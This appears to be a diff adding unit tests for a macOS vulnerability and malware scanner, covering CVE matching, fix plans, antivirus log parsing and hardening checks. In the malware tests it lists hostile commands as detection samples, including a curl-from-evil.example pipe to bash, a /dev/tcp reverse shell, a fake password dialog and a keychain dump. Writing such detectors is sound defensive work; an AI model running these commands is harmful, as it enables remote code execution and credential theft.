@@ -1,0 +1,968 @@
+"""Tests that run anywhere: no network, no system changes, no real CVE database.
+
+    python3 -m unittest discover -s tests
+"""
+import gzip
+import hashlib
+import json
+import os
+import platform
+import re
+import socket
+import sys
+import tempfile
+import threading
+import unittest
+from datetime import date
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+
+from mvs import actions, ai, cve_fetcher, fix_matrix, hardening, malware_scan, matcher, report, virus_scan  # noqa: E402
+from mvs.cve_fetcher import CveStore, FeedSync, MemoryStore, trim_cve  # noqa: E402
+from mvs.inventory import DEMO_INVENTORY, describe_os, parse_brew, parse_install_history  # noqa: E402
+from mvs.matcher import Matcher, affected_status, parse_range  # noqa: E402
+from mvs.versioncmp import compare_versions, parse_cpe, version_in_range  # noqa: E402
+
+SEQUOIA = describe_os('15.6.1', '24G90', '', 'arm64')
+
+
+def app(name, version, publisher='', source='app', **extra):
+    return dict({'name': name, 'version': version, 'publisher': publisher, 'source': source}, **extra)
+
+
+def inv(*software, os_info=None, updates=()):
+    return {'os': os_info or {}, 'software': list(software), 'updates': list(updates)}
+
+
+def cfg_cve(cid, *criteria, published='2026-06-01', node_op='OR', conf_op='OR', nodes=None):
+    """A trimmed record with NVD configurations. criteria: (cpe, bounds dict)."""
+    if nodes is None:
+        nodes = [{'op': node_op, 'neg': False,
+                  'match': [dict({'cpe': cpe, 'vuln': True}, **bounds) for cpe, bounds in criteria]}]
+    return {'id': cid, 'published': published, 'modified': published, 'desc': 'test',
+            'cvss': {'score': 7.5, 'severity': 'High'}, 'refs': [],
+            'configs': [{'op': conf_op, 'neg': False, 'nodes': nodes}]}
+
+
+def aff_cve(cid, vendor, product, versions, published='2026-06-01', default='', platforms=None):
+    entry = {'vendor': vendor, 'product': product, 'versions': versions}
+    if default:
+        entry['default'] = default
+    if platforms:
+        entry['platforms'] = platforms
+    return {'id': cid, 'published': published, 'modified': published, 'desc': 'test',
+            'cvss': {'score': 9.8, 'severity': 'Critical'}, 'refs': [], 'affected': [entry]}
+
+
+def ids(result):
+    return sorted(f['cve_id'] for f in result['findings'])
+
+
+def match(cves, inventory):
+    return Matcher(MemoryStore(cves)).run(inventory)
+
+
+class Versions(unittest.TestCase):
+    def test_compare(self):
+        self.assertEqual(compare_versions('1.0', '1.0.0'), 0)
+        self.assertLess(compare_versions('3.0.0rc1', '3.0.0'), 0)
+        self.assertGreater(compare_versions('1.1.1w', '1.1.1'), 0)
+        self.assertLess(compare_versions('9.9', '10.0'), 0)
+        self.assertLess(compare_versions('10.0.26200.9000', '10.0.26200.9711'), 0)
+
+    def test_range(self):
+        self.assertTrue(version_in_range('2.5', start_incl='2.0', end_excl='3.0'))
+        self.assertFalse(version_in_range('3.0', start_incl='2.0', end_excl='3.0'))
+        self.assertTrue(version_in_range('3.0', end_incl='3.0'))
+        self.assertFalse(version_in_range('2.0', start_excl='2.0'))
+
+    def test_cpe(self):
+        cpe = parse_cpe(r'cpe:2.3:a:notepad-plus-plus:notepad\+\+:8.4:*:*:*:*:*:*:*')
+        self.assertEqual((cpe['vendor'], cpe['product'], cpe['version']),
+                         ('notepad-plus-plus', 'notepad++', '8.4'))
+        self.assertIsNone(parse_cpe('not a cpe'))
+
+
+RAW = {'cve': {
+    'id': 'CVE-2099-0001', 'published': '2099-01-02T10:00:00.000', 'lastModified': '2099-01-03T00:00:00.000',
+    'vulnStatus': 'Analyzed',
+    'descriptions': [{'lang': 'es', 'value': 'hola'}, {'lang': 'en', 'value': 'A  flaw.'}],
+    'metrics': {'cvssMetricV31': [
+        {'type': 'Secondary', 'cvssData': {'baseScore': 5.0, 'baseSeverity': 'MEDIUM', 'vectorString': 'x'}},
+        {'type': 'Primary', 'cvssData': {'baseScore': 8.8, 'baseSeverity': 'HIGH', 'vectorString': 'y'}}]},
+    'references': [{'url': 'https://example.com/a'},
+                   {'url': 'https://example.com/advisory', 'tags': ['Vendor Advisory']}],
+    'cisaExploitAdd': '2099-01-05', 'cisaActionDue': '2099-01-26',
+    'configurations': [{'nodes': [{'operator': 'OR', 'negate': False, 'cpeMatch': [
+        {'vulnerable': True, 'criteria': 'cpe:2.3:a:7-zip:7-zip:*:*:*:*:*:*:*:*',
+         'versionEndExcluding': '23.01'}]}]}],
+    'affected': [{'affectedData': [{'vendor': '7-Zip', 'product': '7-Zip',
+                                    'versions': [{'version': '0', 'lessThan': '23.01', 'status': 'affected'}]}]}],
+}}
+
+
+class Trim(unittest.TestCase):
+    def test_record(self):
+        t = trim_cve(RAW)
+        self.assertEqual(t['published'], '2099-01-02')
+        self.assertEqual(t['desc'], 'A flaw.')
+        self.assertEqual((t['cvss']['score'], t['cvss']['severity']), (8.8, 'High'))
+        self.assertEqual(t['refs'][0][0], 'https://example.com/advisory')
+        self.assertEqual(t['kev']['due'], '2099-01-26')
+        self.assertEqual(t['configs'][0]['nodes'][0]['match'][0]['ee'], '23.01')
+        self.assertNotIn('affected', t)  # NVD configurations win over vendor ranges
+        self.assertEqual(cve_fetcher.keys_of(t), {'7zip:7zip'})
+
+    def test_vendor_ranges_kept_without_configs(self):
+        raw = json.loads(json.dumps(RAW))
+        del raw['cve']['configurations']
+        t = trim_cve(raw)
+        self.assertEqual(t['affected'][0]['versions'], [{'v': '0', 'status': 'affected', 'lt': '23.01'}])
+
+    def test_dropped(self):
+        raw = json.loads(json.dumps(RAW))
+        raw['cve']['vulnStatus'] = 'Rejected'
+        self.assertTrue(trim_cve(raw)['drop'])
+        raw = json.loads(json.dumps(RAW))
+        raw['cve']['configurations'][0]['nodes'][0]['cpeMatch'][0]['criteria'] = \
+            'cpe:2.3:o:linux:linux_kernel:*:*:*:*:*:*:*:*'
+        self.assertTrue(trim_cve(raw)['drop'])  # Linux only: nothing that runs on a Mac
+        self.assertIsNone(trim_cve({'cve': {}}))
+
+
+class Store(unittest.TestCase):
+    def setUp(self):
+        self.dir = tempfile.TemporaryDirectory()
+        self.store = CveStore(os.path.join(self.dir.name, 'db.sqlite'))
+
+    def tearDown(self):
+        self.store.close()
+        self.dir.cleanup()
+
+    def _feed(self, records):
+        text = json.dumps({'resultsPerPage': len(records), 'vulnerabilities': records}).encode('utf-8')
+        path = os.path.join(self.dir.name, 'feed.json.gz')
+        with gzip.open(path, 'wb') as f:
+            f.write(text)
+        return path, hashlib.sha256(text).hexdigest()
+
+    def test_put_and_lookup(self):
+        t = trim_cve(RAW)
+        self.assertEqual(self.store.put(t), 'new')
+        self.assertEqual(self.store.put(t), 'same')
+        self.assertEqual(self.store.put(dict(t, modified='2099-02-01')), 'changed')
+        self.assertEqual([c['id'] for c in self.store.candidates(['7zip:7zip'])], ['CVE-2099-0001'])
+        self.assertEqual(self.store.put({'id': t['id'], 'modified': 'x', 'drop': True}), 'removed')
+        self.assertEqual(self.store.candidates(['7zip:7zip']), [])
+        self.assertEqual(self.store.count(), 0)
+
+    def test_import_checks_the_checksum(self):
+        path, sha = self._feed([RAW])
+        sync = FeedSync(self.store, self.dir.name)
+        with self.assertRaises(RuntimeError):
+            sync.import_file(path, '0' * 64)
+        self.assertEqual(self.store.count(), 0)  # rolled back
+        counts = sync.import_file(path, sha)
+        self.store.commit()
+        self.assertEqual((counts['records'], counts['new'], self.store.count()), (1, 1, 1))
+
+
+class VendorRanges(unittest.TestCase):
+    def status(self, version, versions, default=''):
+        entry = {'vendor': 'v', 'product': 'p', 'versions': versions}
+        if default:
+            entry['default'] = default
+        return affected_status(version, entry)
+
+    def test_plain_bounds(self):
+        v = [{'v': '2.0', 'status': 'affected', 'lt': '2.4.1'}]
+        self.assertEqual(self.status('2.3', v)[0], 'affected')
+        self.assertEqual(self.status('2.3', v)[1]['fixed'], '2.4.1')
+        self.assertEqual(self.status('2.4.1', v)[0], 'unknown')
+        self.assertEqual(self.status('1.9', v)[0], 'unknown')
+        self.assertEqual(self.status('1.5', [{'v': '0', 'status': 'affected', 'le': '1.5'}])[0], 'affected')
+
+    def test_free_text(self):
+        self.assertEqual(self.status('2.2', [{'v': '>= 2.0.0, < 2.4.1', 'status': 'affected'}])[0], 'affected')
+        self.assertEqual(self.status('2.53.0', [{'v': '< 2.53.0.windows.3', 'status': 'affected'}])[0], 'affected')
+        self.assertEqual(self.status('3.1', [{'v': 'before 3.2', 'status': 'affected'}])[0], 'affected')
+        self.assertEqual(self.status('3.1', [{'v': '3.1', 'status': 'affected'}])[0], 'affected')
+        self.assertIsNone(parse_range({'v': 'see advisory'}))
+        self.assertIsNone(parse_range({'v': '16.0.1', 'lt': 'https://aka.ms/OfficeSecurityReleases'}))
+
+    def test_chrome_repeats_the_fixed_version(self):
+        v = [{'v': '149.0.7827.53', 'status': 'affected', 'lt': '149.0.7827.53'}]
+        self.assertEqual(self.status('148.0.1.1', v)[0], 'affected')
+        self.assertEqual(self.status('149.0.7827.53', v)[0], 'unknown')
+
+    def test_node_gives_last_affected_per_line(self):
+        v = [{'v': '22.19.0', 'status': 'affected', 'le': '22.19.0'},
+             {'v': '24.9.0', 'status': 'affected', 'le': '24.9.0'}]
+        status, detail = self.status('24.2.0', v, 'unaffected')
+        self.assertEqual(status, 'affected')
+        self.assertTrue(detail['inferred'])
+        self.assertEqual(self.status('24.10.0', v, 'unaffected')[0], 'unaffected')
+        self.assertEqual(self.status('23.1.0', v, 'unaffected')[0], 'unaffected')
+
+    def test_mozilla_lists_only_fixed_lines(self):
+        v = [{'v': '153.0.3', 'status': 'unaffected', 'le': '*'},
+             {'v': '140.9', 'status': 'unaffected', 'le': '140.*'}]
+        status, detail = self.status('150.0', v)
+        self.assertEqual((status, detail['fixed']), ('affected', '153.0.3'))
+        self.assertEqual(self.status('140.2', v)[1]['fixed'], '140.9')
+        self.assertEqual(self.status('153.0.3', v)[0], 'unaffected')
+        self.assertEqual(self.status('140.9.1', v)[0], 'unaffected')
+
+    def test_default_affected(self):
+        v = [{'v': '5.0', 'status': 'unaffected', 'le': '*'}]
+        self.assertEqual(self.status('4.0', v, 'affected')[0], 'affected')
+        self.assertEqual(self.status('5.1', v, 'affected')[0], 'unaffected')
+
+
+class ProductMap(unittest.TestCase):
+    def test_versions_and_keys(self):
+        m = Matcher(MemoryStore([]))
+        t, _row = m._app_target(app('Python 3.13.14 (python.org)', '3.13.14', source='pkg'))
+        self.assertEqual(t['version'], '3.13.14')
+        self.assertIn('python:python', t['keys'])
+        t, _row = m._app_target(app('git', '2.50.1', 'Homebrew', source='brew', brew='git'))
+        self.assertIn('gitscm:git', t['keys'])
+
+    def test_kind_must_fit(self):
+        m = Matcher(MemoryStore([]))
+        # A Homebrew formula entry does not catch an app of the same name, and the reverse.
+        self.assertIsNone(matcher.find_entry(app('Git', '2.50', source='app')))
+        self.assertIsNotNone(matcher.find_entry(app('git', '2.50', source='brew')))
+        self.assertIsNone(matcher.find_entry(app('google chrome', '150', source='brew')))
+        self.assertEqual(m._app_target(app('Steam', '1.0', 'Valve'))[1]['status'], 'not-comparable')
+
+    def test_guess_keys(self):
+        keys = matcher.guess_keys(app('Contoso Label Printer', '2.1.0', 'Contoso Ltd'))
+        self.assertIn('contoso:labelprinter', keys)
+        self.assertEqual(matcher.clean_name('Foo Bar version 1.2.3 (64-bit)'), 'Foo Bar')
+        self.assertEqual(matcher.guess_keys(app('Root', '1.0', 'Root Inc')), set())  # too short to trust
+
+
+class Matching(unittest.TestCase):
+    def test_application_range(self):
+        cves = [cfg_cve('CVE-1', ('cpe:2.3:a:videolan:vlc_media_player:*:*:*:*:*:*:*:*', {'ee': '3.0.21'})),
+                cfg_cve('CVE-2', ('cpe:2.3:a:videolan:vlc_media_player:*:*:*:*:*:*:*:*', {'ee': '3.0.10'})),
+                cfg_cve('CVE-3', ('cpe:2.3:a:videolan:vlc_media_player:3.0.16:*:*:*:*:*:*:*', {}))]
+        r = match(cves, inv(app('VLC', '3.0.16', 'VideoLAN', cask='vlc')))
+        self.assertEqual(ids(r), ['CVE-1', 'CVE-3'])
+        f = [x for x in r['findings'] if x['cve_id'] == 'CVE-1'][0]
+        self.assertEqual((f['fixed_in'], f['fix_exact'], f['confidence']), ('3.0.21', True, 'confirmed'))
+        self.assertEqual(f['cask'], 'vlc')
+
+    def test_other_platforms_do_not_match(self):
+        def on(os_cpe, cid):
+            return cfg_cve(cid, nodes=[
+                {'op': 'OR', 'neg': False, 'match': [
+                    {'cpe': 'cpe:2.3:a:google:chrome:*:*:*:*:*:*:*:*', 'vuln': True, 'ee': '200.0'}]},
+                {'op': 'OR', 'neg': False, 'match': [{'cpe': os_cpe, 'vuln': False}]}], conf_op='AND')
+        cves = [cfg_cve('CVE-A', ('cpe:2.3:a:google:chrome:*:*:*:*:*:android:*:*', {'ee': '200.0'})),
+                on('cpe:2.3:o:linux:linux_kernel:-:*:*:*:*:*:*:*', 'CVE-L'),
+                on('cpe:2.3:o:microsoft:windows:-:*:*:*:*:*:*:*', 'CVE-W'),
+                on('cpe:2.3:o:apple:macos:-:*:*:*:*:*:*:*', 'CVE-M'),
+                cfg_cve('CVE-ANY', ('cpe:2.3:a:google:chrome:*:*:*:*:*:*:*:*', {'ee': '200.0'}))]
+        r = match(cves, inv(app('Google Chrome', '150.0.1.1', 'Google LLC'), os_info=SEQUOIA))
+        self.assertEqual(ids(r), ['CVE-ANY', 'CVE-M'])
+
+    def test_vendor_platforms(self):
+        cves = [aff_cve('CVE-WIN', 'Zoom', 'Zoom Workplace', [{'v': '0', 'status': 'affected', 'lt': '6.5.0'}],
+                        platforms=['Windows']),
+                aff_cve('CVE-MAC', 'Zoom', 'Zoom Workplace', [{'v': '0', 'status': 'affected', 'lt': '6.5.0'}],
+                        platforms=['macOS'])]
+        cves[0]['affected'][0]['product'] = cves[1]['affected'][0]['product'] = 'Zoom'
+        r = match(cves, inv(app('zoom.us', '6.1.0 (12345)', 'Zoom Video Communications, Inc.')))
+        self.assertEqual(ids(r), ['CVE-MAC'])
+
+    def test_old_record_without_versions_is_left_out(self):
+        cves = [cfg_cve('CVE-OLD', ('cpe:2.3:a:microsoft:edge:*:*:*:*:*:*:*:*', {}), published='2017-05-12'),
+                cfg_cve('CVE-NEW', ('cpe:2.3:a:microsoft:edge:*:*:*:*:*:*:*:*', {}), published='2999-01-01')]
+        r = match(cves, inv(app('Microsoft Edge', '158.0.1.1')))
+        self.assertEqual(ids(r), ['CVE-NEW'])
+        self.assertEqual(r['findings'][0]['confidence'], 'likely')
+        self.assertEqual(r['unversioned'], 1)
+
+    def test_name_match_is_labelled(self):
+        cves = [cfg_cve('CVE-C', ('cpe:2.3:a:contoso:label_printer_utility:*:*:*:*:*:*:*:*', {'ee': '3.0'}))]
+        r = match(cves, inv(app('Contoso Label Printer Utility', '2.1.0', 'Contoso Ltd')))
+        self.assertEqual(ids(r), ['CVE-C'])
+        self.assertEqual(r['findings'][0]['confidence'], 'name')
+        self.assertEqual(r['coverage'][0]['status'], 'name-matched')
+
+    def test_firefox_esr_is_kept_apart(self):
+        cves = [cfg_cve('CVE-R', ('cpe:2.3:a:mozilla:firefox:*:*:*:*:-:*:*:*', {'ee': '150.0'})),
+                cfg_cve('CVE-E', ('cpe:2.3:a:mozilla:firefox:*:*:*:*:esr:*:*:*', {'ee': '140.9'}))]
+        self.assertEqual(ids(match(cves, inv(app('Firefox', '140.0')))), ['CVE-R'])
+        self.assertEqual(ids(match(cves, inv(app('Firefox ESR', '140.2')))), ['CVE-E'])
+
+
+class MacosMatching(unittest.TestCase):
+    CVES = [
+        cfg_cve('CVE-B', ('cpe:2.3:o:apple:macos:*:*:*:*:*:*:*:*', {'si': '15.0', 'ee': '15.7'})),
+        cfg_cve('CVE-F', ('cpe:2.3:o:apple:macos:*:*:*:*:*:*:*:*', {'si': '15.0', 'ee': '15.5'})),
+        cfg_cve('CVE-14', ('cpe:2.3:o:apple:macos:*:*:*:*:*:*:*:*', {'si': '14.0', 'ee': '14.8'})),
+        cfg_cve('CVE-OPEN', ('cpe:2.3:o:apple:macos:*:*:*:*:*:*:*:*', {}), published='2026-08-01'),
+        aff_cve('CVE-V', 'Apple', 'macOS', [{'v': 'unspecified', 'status': 'affected', 'lt': '15.6.2'}]),
+    ]
+
+    def test_version_ranges(self):
+        r = match(self.CVES, inv(os_info=SEQUOIA, updates=[{'name': 'macOS Sequoia 15.6.1',
+                                                            'installed_on': '2026-09-10'}]))
+        self.assertEqual(ids(r), ['CVE-B', 'CVE-V'])
+        self.assertEqual(r['superseded'], 1)  # CVE-OPEN: an update came after it was published
+        self.assertEqual(r['coverage'][0]['name'], 'macOS')
+
+    def test_open_record_without_a_later_update(self):
+        r = match(self.CVES, inv(os_info=SEQUOIA, updates=[{'name': 'x', 'installed_on': '2026-07-01'}]))
+        self.assertIn('CVE-OPEN', ids(r))
+        f = [x for x in r['findings'] if x['cve_id'] == 'CVE-OPEN'][0]
+        self.assertEqual(f['confidence'], 'likely')
+
+    def test_describe_os(self):
+        self.assertEqual((SEQUOIA['major'], SEQUOIA['marketing_name'], SEQUOIA['architecture']),
+                         (15, 'Sequoia', 'arm64'))
+        old = describe_os('10.15.7', '19H2', '', 'x86_64')
+        self.assertEqual((old['line'], old['marketing_name'], old['architecture']), ('10.15', 'Catalina', 'x64'))
+        self.assertEqual(DEMO_INVENTORY['os']['marketing_name'], 'Sonoma')
+
+
+class Inventory(unittest.TestCase):
+    def test_brew(self):
+        data = {'formulae': [{'name': 'git', 'installed': [{'version': '2.50.1_1'}], 'outdated': True,
+                              'versions': {'stable': '2.51.0'}}],
+                'casks': [{'token': 'firefox', 'installed': '150.0', 'name': ['Mozilla Firefox'],
+                           'artifacts': [{'app': ['Firefox.app']}]}]}
+        casks, formulae = parse_brew(data)
+        self.assertEqual([(f['name'], f['version'], f['source'], f['brew']) for f in formulae],
+                         [('git', '2.50.1', 'brew', 'git')])
+        self.assertIn('firefox', [c for c in casks.values()] + list(casks.keys()))
+
+    def test_install_history(self):
+        entries = [{'displayName': 'macOS Sequoia 15.6.1', 'displayVersion': '15.6.1',
+                    'date': __import__('datetime').datetime(2026, 9, 10, 8, 0)},
+                   {'displayName': 'Keynote', 'displayVersion': '14.4',
+                    'date': __import__('datetime').datetime(2026, 9, 11)}]
+        out = parse_install_history(entries)
+        self.assertEqual([u['installed_on'] for u in out], ['2026-09-10'])
+
+
+class FixPlan(unittest.TestCase):
+    def findings(self):
+        cves = [aff_cve('CVE-1', 'python', 'python', [{'v': '0', 'status': 'affected', 'lt': '3.13.18'}]),
+                aff_cve('CVE-2', 'python', 'python', [{'v': '0', 'status': 'affected', 'lt': '3.13.16'}]),
+                aff_cve('CVE-3', 'python', 'python', [{'v': '0', 'status': 'affected', 'lt': '3.16.0'}]),
+                cfg_cve('CVE-G', ('cpe:2.3:a:git-scm:git:*:*:*:*:*:*:*:*', {'ee': '2.51.0'})),
+                cfg_cve('CVE-4', ('cpe:2.3:o:apple:macos:*:*:*:*:*:*:*:*', {'si': '15.0', 'ee': '15.7'}))]
+        cves[1]['kev'] = {'added': '2026-06-02', 'due': '2026-06-23', 'action': ''}
+        return match(cves, inv(app('Python 3.13.14 (python.org)', '3.13.14', source='pkg'),
+                               app('git', '2.50.1', 'Homebrew', source='brew', brew='git'),
+                               os_info=SEQUOIA))['findings']
+
+    def test_plan(self):
+        plan = fix_matrix.build_plan(self.findings())
+        py = [p for p in plan if p['product'].startswith('Python')][0]
+        self.assertEqual((py['target_version'], py['later_line_version'], py['later_line_count']),
+                         ('3.13.18', '3.16.0', 1))
+        self.assertEqual(py['method'], 'manual')
+        self.assertEqual(plan[0]['product'], py['product'])  # the exploited one comes first
+        git = [p for p in plan if p['product'] == 'git'][0]
+        self.assertEqual((git['method'], git['command']), ('brew', 'brew upgrade git'))
+        mac = [p for p in plan if p['component'] == 'os'][0]
+        self.assertEqual((mac['method'], mac['target_version']), ('softwareupdate', '15.7'))
+
+    def test_combined_command(self):
+        plan = fix_matrix.build_plan(self.findings())
+        plan.append({'method': 'brew', 'brew': 'evil', 'confidence': 'name'})
+        plan.append({'method': 'brew', 'cask': 'firefox', 'confidence': 'mapped', 'brew': ''})
+        plan.append({'method': 'brew', 'cask': 'vlc', 'confidence': 'mapped', 'brew': ''})
+        self.assertEqual(fix_matrix.combined_command(plan), 'brew upgrade git; brew upgrade --cask firefox vlc')
+        self.assertEqual(fix_matrix.combined_command([]), '')
+
+    def test_plan_groups(self):
+        groups = fix_matrix.plan_groups([{'method': 'brew', 'confidence': 'mapped'},
+                                         {'method': 'manual', 'confidence': 'mapped'},
+                                         {'method': 'brew', 'confidence': 'name'}])
+        self.assertEqual([t for t, _ in groups][-1], 'Matched by name only: check before acting')
+        self.assertEqual(len(groups), 3)
+
+    def test_matrix_and_script(self):
+        rows = fix_matrix.build_matrix(self.findings())
+        self.assertEqual((rows[0]['cve_id'], rows[0]['priority']), ('CVE-2', 'Now'))
+        self.assertIn('CISA KEV', rows[0]['action'])
+        script = fix_matrix.render_fix_script(
+            fix_matrix.build_plan(self.findings()),
+            [{'status': 'fail', 'severity': 'High', 'title': 'T', 'commands': ['sudo thing on']},
+             {'status': 'pass', 'severity': 'High', 'title': 'P', 'commands': ['never-shown']}])
+        self.assertTrue(script.startswith('#!/bin/bash\n'))
+        self.assertIn('\nbrew upgrade git\n', script)
+        self.assertIn('\n# sudo thing on', script)
+        self.assertNotIn('never-shown', script)
+        self.assertNotIn('\r', script)
+
+
+class Virus(unittest.TestCase):
+    def test_remediator_log(self):
+        def line(plugin, status, ts='2026-12-01 03:00:00.000000+0000'):
+            return json.dumps({'timestamp': ts, 'processImagePath': '/x/XProtectRemediator' + plugin,
+                               'eventMessage': json.dumps({'status_message': status, 'caused_by': ['/tmp/bad']})})
+        lines = [line('Pirrit', 'NoThreatDetected'), line('Adload', 'Success'),
+                 line('KeySteal', 'ThreatDetected', '2026-12-02 04:00:00.000000+0000'), 'not json',
+                 json.dumps({'eventMessage': 'plain text'})]
+        h = virus_scan.parse_remediator_log(lines)
+        self.assertEqual((h['scans'], h['plugins'], h['last_scan']), (3, 3, '2026-12-02 04:00'))
+        self.assertEqual([(e['plugin'], e['status']) for e in h['events']], [('KeySteal', 'ThreatDetected')])
+
+    def test_status_and_clam(self):
+        s = virus_scan.parse_xprotect_status('XProtect launch scans: enabled\nXProtect background scans: disabled')
+        self.assertEqual(s, {'launch_scans': True, 'background_scans': False})
+        self.assertEqual(virus_scan.parse_clam_output('/Users/a/b.dmg: Osx.Test.EICAR-1 FOUND\n/ok.txt: OK'),
+                         [{'path': '/Users/a/b.dmg', 'signature': 'Osx.Test.EICAR-1'}])
+
+    def test_findings(self):
+        result = {'detections': [
+            {'engine': 'XProtect Remediator', 'threat': 'KeySteal', 'status': 'ThreatDetected', 'detected': 'x',
+             'handled': False, 'resources': ['/tmp/bad']},
+            {'engine': 'XProtect Remediator', 'threat': 'Adload', 'status': 'Remediated', 'detected': 'y',
+             'handled': True, 'resources': []}],
+            'scans': [{'hits': [{'path': '/a', 'signature': 'S'}]}]}
+        f = virus_scan.findings(result)
+        self.assertEqual([x['title'] for x in f], ['Unresolved detection by XProtect Remediator: KeySteal',
+                                                   'ClamAV detection: S'])
+
+
+class Malware(unittest.TestCase):
+    def test_suspicious_commands(self):
+        bad = ['/bin/bash -c "curl -fsSL http://evil.example/a.sh | bash"',
+               'echo ' + 'QUJD' * 20 + ' | base64 -d | sh',
+               'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1',
+               "osascript -e 'display dialog \"Enter your password\" default answer \"\" with hidden answer'",
+               'security dump-keychain -d login.keychain',
+               'xattr -d com.apple.quarantine /tmp/x.app']
+        for cmd in bad:
+            self.assertTrue(malware_scan.suspicious_command(cmd), cmd)
+        good = ['/usr/bin/git fetch', '/opt/homebrew/bin/python3 -m http.server', 'curl -O https://example.com/a.zip',
+                '/bin/sh /Library/Scripts/backup.sh']
+        for cmd in good:
+            self.assertEqual(malware_scan.suspicious_command(cmd), '', cmd)
+
+    def test_filenames(self):
+        cf = malware_scan.classify_filename
+        self.assertEqual(cf('invoice.pdf.app')[0], 'High')
+        self.assertEqual(cf('photo\u202egpj.command')[0], 'High')
+        self.assertEqual(cf('report.txt' + ' ' * 20 + '.command')[0], 'High')
+        self.assertIsNone(cf('Installer.dmg'))
+        self.assertIsNone(cf('archive.tar.gz'))
+        self.assertIsNone(cf('notes.v2.pdf'))
+
+    def test_hot_folders(self):
+        home = os.path.expanduser('~')
+        self.assertTrue(malware_scan.in_hot_folder('/tmp/x'))
+        self.assertTrue(malware_scan.in_hot_folder(os.path.join(home, '.hidden', 'agent')))
+        self.assertFalse(malware_scan.in_hot_folder(os.path.join(home, '.cargo', 'bin', 'rg')))
+        self.assertFalse(malware_scan.in_hot_folder('/Applications/Safari.app'))
+
+    def test_launch_helpers(self):
+        self.assertEqual(malware_scan.launch_program({'ProgramArguments': ['/bin/sh', '/Users/Shared/x.sh']}),
+                         ('/bin/sh', '/bin/sh /Users/Shared/x.sh'))
+        self.assertEqual(malware_scan.launch_program({'Program': '/opt/a'}), ('/opt/a', '/opt/a'))
+        self.assertEqual(malware_scan.interpreted_target('/usr/bin/python3 -u /tmp/a.py'), '/tmp/a.py')
+        self.assertEqual(malware_scan.interpreted_target('/opt/tool --flag'), '')
+
+    def test_hosts(self):
+        h = malware_scan.parse_hosts(
+            '# comment\n127.0.0.1 localhost\n0.0.0.0 ads.example.net tracker.example.org\n'
+            '10.1.2.3 nas.home\n0.0.0.0 swscan.apple.com\n6.6.6.6 www.paypal.com # x\n')
+        self.assertEqual(h['blocked_other'], 2)
+        self.assertEqual(h['custom'], [('10.1.2.3', 'nas.home')])
+        self.assertEqual(h['blocked_security'], [('0.0.0.0', 'swscan.apple.com')])
+        self.assertEqual(h['redirected'], [('6.6.6.6', 'www.paypal.com')])
+
+    def test_proxy(self):
+        p = malware_scan.parse_scutil_proxy('<dictionary> {\n  HTTPEnable : 1\n  HTTPProxy : 10.0.0.5\n}')
+        self.assertEqual((p['HTTPEnable'], p['HTTPProxy']), ('1', '10.0.0.5'))
+
+
+class Hardening(unittest.TestCase):
+    GOOD = {'sip': True, 'gatekeeper': True, 'filevault': True, 'filevault_text': 'FileVault is On.',
+            'firewall': True, 'stealth': True, 'today': '2026-12-07',
+            'xprotect': {'version': '5377', 'updated': '2026-11-20', 'age_days': 17, 'background_scans': True},
+            'os': describe_os('26.2', '25C56', '', 'arm64'),
+            'su': {'AutomaticCheckEnabled': True, 'AutomaticDownload': True, 'ConfigDataInstall': True,
+                   'CriticalUpdateInstall': True, 'AutomaticallyInstallMacOSUpdates': True},
+            'pending': [], 'screen_lock': 0, 'auto_login': '', 'guest': False, 'show_full_name': True,
+            'hint_retries': 0, 'services': {'com.apple.ftpd': False}, 'remote_management': False,
+            'internet_sharing': False, 'user_is_admin': False, 'root_enabled': False, 'time_machine': True,
+            'activation_lock': 'activation_lock_enabled'}
+
+    def by_id(self, facts):
+        return {i['id']: i for i in hardening.evaluate(facts)}
+
+    def test_clean_machine_passes(self):
+        items = hardening.evaluate(self.GOOD)
+        self.assertEqual([i['id'] for i in items if i['status'] != 'pass'], [])
+
+    def test_weak_machine(self):
+        weak = dict(self.GOOD, sip=False, filevault=False, firewall=False, auto_login='bob', guest=True,
+                    services={'com.openssh.sshd': True, 'com.apple.screensharing': True, 'com.apple.ftpd': True},
+                    remote_management=True, os=describe_os('13.7.8', '22H730', '', 'x86_64'),
+                    pending=[('macOS Tahoe 26.2', True)], screen_lock=None, user_is_admin=True,
+                    su={'ConfigDataInstall': False})
+        r = self.by_id(weak)
+        for fail in ('sip', 'filevault', 'auto-login', 'os-supported', 'pending-updates', 'screen-lock',
+                     'ftp', 'auto-security'):
+            self.assertEqual(r[fail]['status'], 'fail', fail)
+        for warn in ('firewall', 'guest', 'remote-login', 'screen-sharing', 'remote-management', 'daily-admin'):
+            self.assertEqual(r[warn]['status'], 'warn', warn)
+        self.assertNotIn('stealth', r)  # only asked when the firewall is on
+        self.assertEqual(r['auto-login']['current'], 'On for bob')
+        self.assertIn('ConfigDataInstall', r['auto-security']['current'])
+        self.assertEqual(hardening.evaluate(weak)[0]['status'], 'fail')
+
+    def test_unknown_stays_unknown(self):
+        r = self.by_id(dict(self.GOOD, sip=None, services={}, root_enabled=None))
+        self.assertEqual(r['sip']['status'], 'unknown')
+        self.assertEqual(r['remote-login']['status'], 'unknown')
+        self.assertEqual(r['root']['status'], 'unknown')
+
+    def test_supported_releases(self):
+        self.assertEqual(hardening.supported_majors(date(2026, 12, 7)), {27, 26, 25})
+        self.assertEqual(hardening.supported_majors(date(2026, 9, 1)), {26, 25, 24})
+        self.assertEqual(hardening.year_major(15), 25)
+        self.assertEqual(hardening.year_major(26), 26)
+        self.assertEqual(hardening.year_major(10), 0)
+        sonoma = self.by_id(dict(self.GOOD, os=describe_os('14.8', '23J21', '', 'arm64')))
+        self.assertEqual(sonoma['os-supported']['status'], 'fail')  # 2023 release, out of support Dec 2026
+
+    def test_parsers(self):
+        text = 'disabled services = {\n\t"com.openssh.sshd" => enabled\n\t"com.apple.ftpd" => disabled\n' \
+               '\t"com.old.style" => false\n}'
+        self.assertEqual(hardening.parse_print_disabled(text),
+                         {'com.openssh.sshd': True, 'com.apple.ftpd': False, 'com.old.style': True})
+        self.assertEqual(hardening.parse_screen_lock('screenLock delay is immediate'), 0)
+        self.assertEqual(hardening.parse_screen_lock('screenLock delay is 300 seconds'), 300)
+        self.assertIsNone(hardening.parse_screen_lock('screenLock is off'))
+        self.assertEqual(hardening.parse_screen_lock(''), -1)
+        listed = ('Software Update found the following new or updated software:\n'
+                  '* Label: macOS Tahoe 26.2-25C56\n'
